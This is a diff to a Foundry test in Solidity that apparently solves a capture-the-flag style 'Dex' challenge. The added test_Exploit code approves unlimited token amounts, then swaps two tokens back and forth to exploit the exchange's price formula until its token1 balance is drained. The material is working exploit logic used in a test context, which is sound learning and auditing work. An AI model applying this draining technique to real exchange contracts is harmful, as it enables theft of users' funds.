@@ -3,6 +3,7 @@ pragma solidity ^0.8.13;
 
 import {Test, console} from "forge-std/Test.sol";
 import {Dex, SwappableToken} from "../src/Dex.sol";
+import {IERC20} from "@openzeppelin/contracts/token/ERC20/IERC20.sol";
 
 contract DexTest is Test {
     SwappableToken public swappabletoken1;
@@ -34,6 +35,30 @@ contract DexTest is Test {
 
     function test_Exploit() public {
        //Execute the attacker here.
+       vm.startPrank(attacker);
+
+       swappabletoken1.approve(address(dex), type(uint256).max);
+       swappabletoken2.approve(address(dex), type(uint256).max);
+
+       address from = address(swappabletoken1);
+       address to = address(swappabletoken2);
+
+       uint256 step = 1;
+
+       while (swappabletoken1.balanceOf(address(dex)) >0 ) {
+        uint256 attackerBal = IERC20(from).balanceOf(attacker);
+        uint256 dexBal  =  IERC20(from).balanceOf(address(dex));
+
+        uint256 amountToSwap = attackerBal < dexBal ? attackerBal : dexBal;
+        dex.swap(from,to, amountToSwap);
+
+        (from, to) = (to, from);
+
+
+       }
+       vm.stopPrank();
+
+       
 
         is_Drained();
     }
